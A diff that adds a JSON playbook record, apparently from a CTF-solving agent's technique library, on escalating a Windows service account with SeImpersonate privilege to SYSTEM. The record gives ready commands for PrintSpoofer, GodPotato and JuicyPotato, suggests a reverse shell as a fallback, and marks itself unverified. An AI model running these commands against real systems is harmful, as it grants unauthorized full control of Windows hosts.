@@ -1,0 +1,385 @@
+{
+  "schema_version": "2.0",
+  "record_scope": "technique",
+  "search_visibility": "technique",
+  "aliases": [
+    "SeImpersonate",
+    "Potato attack",
+    "PrintSpoofer",
+    "GodPotato",
+    "JuicyPotato"
+  ],
+  "related_techniques": [
+    "privilege-escalation"
+  ],
+  "required_evidence": [
+    {
+      "kind": "artifact",
+      "description": "whoami /priv output showing SeImpersonatePrivilege",
+      "required": true,
+      "source": ""
+    },
+    {
+      "kind": "artifact",
+      "description": "Command output proving SYSTEM execution",
+      "required": true,
+      "source": ""
+    }
+  ],
+  "prerequisite_checks": [],
+  "tool_details": [],
+  "expected_results": {
+    "success_criteria": [
+      "SYSTEM command execution",
+      "Privileged file readable",
+      "Flag recovered"
+    ],
+    "artifacts": [
+      "privilege list",
+      "SYSTEM command output"
+    ],
+    "confidence": "high"
+  },
+  "failure_modes": [
+    {
+      "symptom": "Potato tool fails with an RPC error",
+      "likely_cause": "Patched or wrong build variant",
+      "alternative": "Try another Potato family or a named-pipe impersonation route",
+      "next_technique": "seimpersonate"
+    }
+  ],
+  "difficulty_rationale": "",
+  "estimated_time": {
+    "min_minutes": 10,
+    "max_minutes": 35,
+    "notes": "Build-to-tool mismatch is the main delay."
+  },
+  "secrets_policy": {
+    "scope": "technique",
+    "contains_live_secrets": false,
+    "redaction": "flags,credentials,tokens,private_keys",
+    "challenge_context_ref": ""
+  },
+  "challenge_context": {},
+  "quality_flags": [],
+  "id": "gap-windows-token-impersonation",
+  "technique_id": "TECH-C9EB88B5D90C6ADE",
+  "name": "Windows token impersonation — SeImpersonate to SYSTEM",
+  "category": "active-directory",
+  "schema_category": "",
+  "subcategory": "windows_token",
+  "platform": "Windows Server with a service account foothold",
+  "difficulty": "medium",
+  "os": "",
+  "services": [],
+  "technologies": [
+    "Windows",
+    "Win32 tokens",
+    "Named pipes",
+    "DCOM"
+  ],
+  "description": "When a foothold holds SeImpersonatePrivilege or SeAssignPrimaryTokenPrivilege, coerce a SYSTEM service into connecting and impersonate its token. PrintSpoofer, GodPotato, and JuicyPotato implement this for different Windows builds.",
+  "concept": "Service accounts commonly hold impersonation privileges; a coerced SYSTEM connection yields an impersonation token that can be used to run commands as SYSTEM.",
+  "objective": "Escalate from a service account with impersonation privileges to SYSTEM.",
+  "prerequisites": [],
+  "indicators": [
+    "whoami /priv shows SeImpersonatePrivilege Enabled",
+    "IIS app pool, MSSQL, or service account foothold",
+    "Windows build determines the Potato variant",
+    "No admin rights but service-level token"
+  ],
+  "flag_method": {
+    "method": "Read the admin/root flag as SYSTEM.",
+    "location": "C:\\Users\\Administrator\\Desktop\\ or C:\\flag.txt.",
+    "format": "PREFIX{placeholder}"
+  },
+  "lessons_learned": [
+    "SeImpersonate is the service-account equivalent of admin.",
+    "Build number decides which Potato works.",
+    "PrintSpoofer needs an interactive-ish token; GodPotato is more forgiving."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "local",
+    "author": "ctf-hunter session",
+    "retrieved_at": "2026-12-02"
+  },
+  "source_urls": [],
+  "source_repository": "local",
+  "author": "ctf-hunter session",
+  "license": "",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Derived from challenge write-ups in the local corpus; method was not independently re-executed.",
+    "evidence": "Corpus prevalence and command patterns extracted from indexed challenge records.",
+    "method": "",
+    "independent": false,
+    "reproduced_at": "",
+    "evidence_level": "",
+    "reviewer": "",
+    "updated_at": "2026-12-02T07:34:30.710972+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Derived from challenge write-ups in the local corpus; method was not independently re-executed. Corpus prevalence and command patterns extracted from indexed challenge records.",
+  "when": {
+    "signals": [
+      "SeImpersonatePrivilege",
+      "service account shell",
+      "Windows Server 2016-2022"
+    ],
+    "services": [],
+    "os": "windows",
+    "not_for": []
+  },
+  "steps": [
+    {
+      "id": "privs",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Check impersonation privileges",
+      "action": "List privileges and the account context; confirm SeImpersonate or SeAssignPrimaryToken.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "whoami /all; whoami /priv",
+      "commands": [
+        {
+          "shell": "whoami /all; whoami /priv",
+          "description": "",
+          "expected": "SeImpersonatePrivilege listed as Enabled."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "SeImpersonatePrivilege listed as Enabled.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If disabled, use a token-stealing primitive from an admin context first.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "variant",
+      "order": 2,
+      "phase": "analysis",
+      "title": "Choose the Potato variant for the build",
+      "action": "Identify the OS build, then pick PrintSpoofer (2016/2019), GodPotato (2019-2022), or JuicyPotato (older).",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "systeminfo | findstr /B /C:'OS Name' /C:'OS Version'; cmd /c ver",
+      "commands": [
+        {
+          "shell": "systeminfo | findstr /B /C:'OS Name' /C:'OS Version'; cmd /c ver",
+          "description": "",
+          "expected": "Build number that maps to a working tool."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Build number that maps to a working tool.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "GodPotato covers the widest range; try it first on modern builds.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "exploit",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Trigger the impersonation",
+      "action": "Run the tool to coerce a SYSTEM token and execute a command.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "PrintSpoofer64.exe -i -c cmd; GodPotato.exe -cmd \"cmd /c whoami\"; JuicyPotato.exe -l 1337 -p cmd.exe -t *",
+      "commands": [
+        {
+          "shell": "PrintSpoofer64.exe -i -c cmd; GodPotato.exe -cmd \"cmd /c whoami\"; JuicyPotato.exe -l 1337 -p cmd.exe -t *",
+          "description": "",
+          "expected": "Command runs as NT AUTHORITY\\SYSTEM."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Command runs as NT AUTHORITY\\SYSTEM.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Start a listener and use a reverse shell command instead of cmd.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "flag",
+      "order": 4,
+      "phase": "verification",
+      "title": "Read the privileged flag",
+      "action": "Use the SYSTEM shell to read the protected file.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "whoami; type C:\\Users\\Administrator\\Desktop\\root.txt; type C:\\flag.txt",
+      "commands": [
+        {
+          "shell": "whoami; type C:\\Users\\Administrator\\Desktop\\root.txt; type C:\\flag.txt",
+          "description": "",
+          "expected": "Flag contents."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Flag contents.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Search common paths: C:\\Users\\*, C:\\inetpub\\*, C:\\ProgramData\\*.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "privs",
+      "order": 1,
+      "phase": "analysis",
+      "title": "Check impersonation privileges",
+      "action": "List privileges and the account context; confirm SeImpersonate or SeAssignPrimaryToken.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "whoami /all; whoami /priv",
+      "commands": [
+        {
+          "shell": "whoami /all; whoami /priv",
+          "description": "",
+          "expected": "SeImpersonatePrivilege listed as Enabled."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "SeImpersonatePrivilege listed as Enabled.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "If disabled, use a token-stealing primitive from an admin context first.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "variant",
+      "order": 2,
+      "phase": "analysis",
+      "title": "Choose the Potato variant for the build",
+      "action": "Identify the OS build, then pick PrintSpoofer (2016/2019), GodPotato (2019-2022), or JuicyPotato (older).",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "systeminfo | findstr /B /C:'OS Name' /C:'OS Version'; cmd /c ver",
+      "commands": [
+        {
+          "shell": "systeminfo | findstr /B /C:'OS Name' /C:'OS Version'; cmd /c ver",
+          "description": "",
+          "expected": "Build number that maps to a working tool."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Build number that maps to a working tool.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "GodPotato covers the widest range; try it first on modern builds.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "exploit",
+      "order": 3,
+      "phase": "exploitation",
+      "title": "Trigger the impersonation",
+      "action": "Run the tool to coerce a SYSTEM token and execute a command.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "PrintSpoofer64.exe -i -c cmd; GodPotato.exe -cmd \"cmd /c whoami\"; JuicyPotato.exe -l 1337 -p cmd.exe -t *",
+      "commands": [
+        {
+          "shell": "PrintSpoofer64.exe -i -c cmd; GodPotato.exe -cmd \"cmd /c whoami\"; JuicyPotato.exe -l 1337 -p cmd.exe -t *",
+          "description": "",
+          "expected": "Command runs as NT AUTHORITY\\SYSTEM."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Command runs as NT AUTHORITY\\SYSTEM.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Start a listener and use a reverse shell command instead of cmd.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    },
+    {
+      "id": "flag",
+      "order": 4,
+      "phase": "verification",
+      "title": "Read the privileged flag",
+      "action": "Use the SYSTEM shell to read the protected file.",
+      "purpose": "",
+      "precondition": "",
+      "tools": [],
+      "command": "whoami; type C:\\Users\\Administrator\\Desktop\\root.txt; type C:\\flag.txt",
+      "commands": [
+        {
+          "shell": "whoami; type C:\\Users\\Administrator\\Desktop\\root.txt; type C:\\flag.txt",
+          "description": "",
+          "expected": "Flag contents."
+        }
+      ],
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "Flag contents.",
+      "evidence": "",
+      "success_criteria": [],
+      "next_step": "",
+      "fallback": "Search common paths: C:\\Users\\*, C:\\inetpub\\*, C:\\ProgramData\\*.",
+      "failure_alternatives": [],
+      "timeout_seconds": 0,
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "whoami",
+    "PrintSpoofer",
+    "GodPotato",
+    "JuicyPotato",
+    "Incognito",
+    "meterpreter"
+  ],
+  "playbook_type": "technique",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-12-02T07:34:30.711287+00:00",
+  "updated_at": "2026-12-02T07:34:30.711297+00:00"
+}
